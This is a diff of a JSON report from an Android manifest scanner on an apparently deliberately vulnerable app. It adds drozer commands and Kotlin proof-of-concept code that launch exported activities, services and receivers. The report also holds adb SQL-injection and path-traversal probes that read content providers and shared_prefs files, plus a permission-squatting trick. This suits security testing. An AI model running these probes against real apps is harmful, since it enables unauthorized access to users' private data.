@@ -2,12 +2,17 @@
   "schema_version": 2,
   "tool": {
     "name": "AndroidManifestExplorer",
-    "version": "2.4.0"
+    "version": "3.0.0"
   },
   "package": "com.manifestexploitable.app",
+  "app_version": {
+    "code": null,
+    "name": null
+  },
   "input": {
     "kind": "xml",
-    "resources": false
+    "resources": false,
+    "smali": false
   },
   "sdk": {
     "minSdkVersion": 21,
@@ -33,6 +38,16 @@
   "special_permissions": [],
   "permission_max_sdk": {},
   "permissions": {
+    "requested": [
+      "android.permission.CAMERA",
+      "android.permission.READ_SMS",
+      "android.permission.RECORD_AUDIO",
+      "android.permission.ACCESS_FINE_LOCATION",
+      "android.permission.READ_CONTACTS",
+      "android.permission.WRITE_EXTERNAL_STORAGE",
+      "android.permission.INTERNET",
+      "android.permission.VIBRATE"
+    ],
     "declared": [
       {
         "name": "com.manifestexploitable.app.ACCESS_ACCOUNTS",
@@ -257,7 +272,11 @@
       "adb_commands": [
         "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.TransferActivity\""
       ],
-      "command_notes": []
+      "command_notes": [],
+      "drozer_commands": [
+        "run app.activity.start --component com.manifestexploitable.app com.manifestexploitable.app.TransferActivity"
+      ],
+      "poc_kotlin": "// PoC: start com.manifestexploitable.app.TransferActivity from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.TransferActivity\")\n}\nstartActivity(intent)"
     },
     {
       "type": "activity",
@@ -298,6 +317,10 @@
         "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.DeepLinkActivity\""
       ],
       "command_notes": [],
+      "drozer_commands": [
+        "run app.activity.start --component com.manifestexploitable.app com.manifestexploitable.app.DeepLinkActivity"
+      ],
+      "poc_kotlin": "// PoC: start com.manifestexploitable.app.DeepLinkActivity from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.DeepLinkActivity\")\n}\nstartActivity(intent)",
       "deep_links": [
         {
           "uri": "manifestexploitable://open/transfer",
@@ -305,7 +328,8 @@
           "action": "android.intent.action.VIEW",
           "has_default_category": true,
           "auto_verify": false,
-          "attack_command": "adb shell \"am start -W -a android.intent.action.VIEW -d 'manifestexploitable://open/transfer' com.manifestexploitable.app\""
+          "attack_command": "adb shell \"am start -W -a android.intent.action.VIEW -d 'manifestexploitable://open/transfer' com.manifestexploitable.app\"",
+          "drozer_command": "run app.activity.start --action android.intent.action.VIEW --data-uri manifestexploitable://open/transfer"
         },
         {
           "uri": "https://manifestexploitable.com/account/.*",
@@ -313,7 +337,8 @@
           "action": "android.intent.action.VIEW",
           "has_default_category": true,
           "auto_verify": false,
-          "attack_command": "adb shell \"am start -W -a android.intent.action.VIEW -d 'https://manifestexploitable.com/account/test' com.manifestexploitable.app\""
+          "attack_command": "adb shell \"am start -W -a android.intent.action.VIEW -d 'https://manifestexploitable.com/account/test' com.manifestexploitable.app\"",
+          "drozer_command": "run app.activity.start --action android.intent.action.VIEW --data-uri https://manifestexploitable.com/account/test"
         }
       ]
     },
@@ -338,7 +363,11 @@
       ],
       "command_notes": [
         "Needs com.manifestexploitable.app.ACCESS_ACCOUNTS. adb shell (uid 2000) holds some permissions apps can't get and lacks others, so the result from adb doesn't show what another app can do."
-      ]
+      ],
+      "drozer_commands": [
+        "run app.activity.start --component com.manifestexploitable.app com.manifestexploitable.app.AdminPanelActivity"
+      ],
+      "poc_kotlin": "// PoC: start com.manifestexploitable.app.AdminPanelActivity from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\n//   <uses-permission android:name=\"com.manifestexploitable.app.ACCESS_ACCOUNTS\" />\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.AdminPanelActivity\")\n}\nstartActivity(intent)"
     },
     {
       "type": "receiver",
@@ -368,7 +397,11 @@
       "command_notes": [
         "Protected broadcast: only the system may send android.provider.Telephony.SMS_RECEIVED. adb shell gets a SecurityException for it; run the command as root (for example on an emulator).",
         "The last command sends no action, so adb can run it, but receivers that check the action ignore it."
-      ]
+      ],
+      "drozer_commands": [
+        "run app.broadcast.send --component com.manifestexploitable.app com.manifestexploitable.app.SmsInterceptReceiver --action android.provider.Telephony.SMS_RECEIVED"
+      ],
+      "poc_kotlin": "// PoC: send a broadcast to com.manifestexploitable.app.SmsInterceptReceiver from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\n// android.provider.Telephony.SMS_RECEIVED is a protected broadcast that only the system may send: the intent below has no action.\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.SmsInterceptReceiver\")\n}\nsendBroadcast(intent)"
     },
     {
       "type": "receiver",
@@ -388,7 +421,11 @@
       "adb_commands": [
         "adb shell \"am broadcast -n com.manifestexploitable.app/com.manifestexploitable.app.AdminCommandReceiver\""
       ],
-      "command_notes": []
+      "command_notes": [],
+      "drozer_commands": [
+        "run app.broadcast.send --component com.manifestexploitable.app com.manifestexploitable.app.AdminCommandReceiver"
+      ],
+      "poc_kotlin": "// PoC: send a broadcast to com.manifestexploitable.app.AdminCommandReceiver from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.AdminCommandReceiver\")\n}\nsendBroadcast(intent)"
     },
     {
       "type": "service",
@@ -417,7 +454,11 @@
       ],
       "command_notes": [
         "'am startservice' fails while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app."
-      ]
+      ],
+      "drozer_commands": [
+        "run app.service.start --component com.manifestexploitable.app com.manifestexploitable.app.DataSyncService --action com.manifestexploitable.app.action.SYNC"
+      ],
+      "poc_kotlin": "// PoC: start com.manifestexploitable.app.DataSyncService from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.DataSyncService\")\n    action = \"com.manifestexploitable.app.action.SYNC\"\n}\nstartService(intent)  // startForegroundService(intent) if the app is in the background"
     },
     {
       "type": "provider",
@@ -449,7 +490,15 @@
           "sqli_error_test": "adb shell \"content query --uri content://com.manifestexploitable.app.accounts/ --where \\\"'\\\"\"",
           "sqli_projection_test": "adb shell \"content query --uri content://com.manifestexploitable.app.accounts/ --projection '* FROM sqlite_master--'\"",
           "lfi_test": "adb shell \"content read --uri content://com.manifestexploitable.app.accounts/../../../../../../../../data/data/com.manifestexploitable.app/shared_prefs/com.manifestexploitable.app_preferences.xml\"",
-          "lfi_encoded_test": "adb shell \"content read --uri content://com.manifestexploitable.app.accounts/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2Fcom.manifestexploitable.app%2Fshared_prefs%2Fcom.manifestexploitable.app_preferences.xml\""
+          "lfi_encoded_test": "adb shell \"content read --uri content://com.manifestexploitable.app.accounts/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2Fcom.manifestexploitable.app%2Fshared_prefs%2Fcom.manifestexploitable.app_preferences.xml\"",
+          "drozer": [
+            "run app.provider.query content://com.manifestexploitable.app.accounts/",
+            "run app.provider.query content://com.manifestexploitable.app.accounts/ --selection \"'\"",
+            "run app.provider.query content://com.manifestexploitable.app.accounts/ --projection \"* FROM sqlite_master--\"",
+            "run app.provider.read content://com.manifestexploitable.app.accounts/../../../../../../../../data/data/com.manifestexploitable.app/shared_prefs/com.manifestexploitable.app_preferences.xml",
+            "run scanner.provider.injection -a content://com.manifestexploitable.app.accounts/",
+            "run scanner.provider.traversal -a content://com.manifestexploitable.app.accounts/"
+          ]
         }
       ],
       "path_permissions": [
@@ -463,7 +512,8 @@
           "readPermission": "com.manifestexploitable.app.ACCESS_ACCOUNTS",
           "writePermission": "com.manifestexploitable.app.ACCESS_ACCOUNTS"
         }
-      ]
+      ],
+      "poc_kotlin": "// PoC: query com.manifestexploitable.app.AccountsProvider from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.net.Uri, android.util.Log\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\nval uri = Uri.parse(\"content://com.manifestexploitable.app.accounts/\")\ncontentResolver.query(uri, null, null, null, null)?.use { cursor ->\n    while (cursor.moveToNext()) {\n        val row = (0 until cursor.columnCount).joinToString {\n            \"${cursor.getColumnName(it)}=${runCatching { cursor.getString(it) }.getOrNull()}\"\n        }\n        Log.d(\"PoC\", row)\n    }\n}"
     },
     {
       "type": "provider",
@@ -495,9 +545,18 @@
           "sqli_error_test": "adb shell \"content query --uri content://com.manifestexploitable.app.userdata/ --where \\\"'\\\"\"",
           "sqli_projection_test": "adb shell \"content query --uri content://com.manifestexploitable.app.userdata/ --projection '* FROM sqlite_master--'\"",
           "lfi_test": "adb shell \"content read --uri content://com.manifestexploitable.app.userdata/../../../../../../../../data/data/com.manifestexploitable.app/shared_prefs/com.manifestexploitable.app_preferences.xml\"",
-          "lfi_encoded_test": "adb shell \"content read --uri content://com.manifestexploitable.app.userdata/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2Fcom.manifestexploitable.app%2Fshared_prefs%2Fcom.manifestexploitable.app_preferences.xml\""
+          "lfi_encoded_test": "adb shell \"content read --uri content://com.manifestexploitable.app.userdata/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2Fcom.manifestexploitable.app%2Fshared_prefs%2Fcom.manifestexploitable.app_preferences.xml\"",
+          "drozer": [
+            "run app.provider.query content://com.manifestexploitable.app.userdata/",
+            "run app.provider.query content://com.manifestexploitable.app.userdata/ --selection \"'\"",
+            "run app.provider.query content://com.manifestexploitable.app.userdata/ --projection \"* FROM sqlite_master--\"",
+            "run app.provider.read content://com.manifestexploitable.app.userdata/../../../../../../../../data/data/com.manifestexploitable.app/shared_prefs/com.manifestexploitable.app_preferences.xml",
+            "run scanner.provider.injection -a content://com.manifestexploitable.app.userdata/",
+            "run scanner.provider.traversal -a content://com.manifestexploitable.app.userdata/"
+          ]
         }
-      ]
+      ],
+      "poc_kotlin": "// PoC: query com.manifestexploitable.app.UserDataProvider from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.net.Uri, android.util.Log\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\n//   <uses-permission android:name=\"com.manifestexploitable.app.ACCESS_ACCOUNTS\" />\nval uri = Uri.parse(\"content://com.manifestexploitable.app.userdata/\")\ncontentResolver.query(uri, null, null, null, null)?.use { cursor ->\n    while (cursor.moveToNext()) {\n        val row = (0 until cursor.columnCount).joinToString {\n            \"${cursor.getColumnName(it)}=${runCatching { cursor.getString(it) }.getOrNull()}\"\n        }\n        Log.d(\"PoC\", row)\n    }\n}"
     },
     {
       "type": "activity",
@@ -518,7 +577,11 @@
       "adb_commands": [
         "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.HiddenDebugActivity\""
       ],
-      "command_notes": []
+      "command_notes": [],
+      "drozer_commands": [
+        "run app.activity.start --component com.manifestexploitable.app com.manifestexploitable.app.HiddenDebugActivity"
+      ],
+      "poc_kotlin": "// PoC: start com.manifestexploitable.app.HiddenDebugActivity from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.HiddenDebugActivity\")\n}\nstartActivity(intent)"
     },
     {
       "type": "service",
@@ -542,7 +605,11 @@
       "command_notes": [
         "'am startservice' fails while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app.",
         "Needs com.manifestexploitable.app.VIEW_TRANSACTIONS. adb shell (uid 2000) holds some permissions apps can't get and lacks others, so the result from adb doesn't show what another app can do."
-      ]
+      ],
+      "drozer_commands": [
+        "run app.service.start --component com.manifestexploitable.app com.manifestexploitable.app.RemoteControlService"
+      ],
+      "poc_kotlin": "// PoC: start com.manifestexploitable.app.RemoteControlService from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\n//   <permission android:name=\"com.manifestexploitable.app.VIEW_TRANSACTIONS\" android:protectionLevel=\"normal\" />  <!-- the app doesn't declare it: declare it first (permission squatting) -->\n//   <uses-permission android:name=\"com.manifestexploitable.app.VIEW_TRANSACTIONS\" />\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.RemoteControlService\")\n}\nstartService(intent)  // startForegroundService(intent) if the app is in the background"
     },
     {
       "type": "activity",
@@ -572,7 +639,11 @@
       "adb_commands": [
         "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.MainActivity -a android.intent.action.MAIN -c android.intent.category.LAUNCHER\""
       ],
-      "command_notes": []
+      "command_notes": [],
+      "drozer_commands": [
+        "run app.activity.start --component com.manifestexploitable.app com.manifestexploitable.app.MainActivity --action android.intent.action.MAIN --category android.intent.category.LAUNCHER"
+      ],
+      "poc_kotlin": "// PoC: start com.manifestexploitable.app.MainActivity from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.MainActivity\")\n    action = \"android.intent.action.MAIN\"\n    addCategory(\"android.intent.category.LAUNCHER\")\n}\nstartActivity(intent)"
     },
     {
       "type": "service",
@@ -596,7 +667,11 @@
       "command_notes": [
         "'am startservice' fails while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app.",
         "Needs android.permission.BIND_JOB_SERVICE. adb shell (uid 2000) holds some permissions apps can't get and lacks others, so the result from adb doesn't show what another app can do."
-      ]
+      ],
+      "drozer_commands": [
+        "run app.service.start --component com.manifestexploitable.app com.manifestexploitable.app.SyncJobService"
+      ],
+      "poc_kotlin": "// PoC: start com.manifestexploitable.app.SyncJobService from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.content.Intent\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\n//   <!-- android.permission.BIND_JOB_SERVICE: only the system can hold it, so this PoC can't reach the component -->\nval intent = Intent().apply {\n    setClassName(\"com.manifestexploitable.app\", \"com.manifestexploitable.app.SyncJobService\")\n}\nstartService(intent)  // startForegroundService(intent) if the app is in the background"
     }
   ]
 }
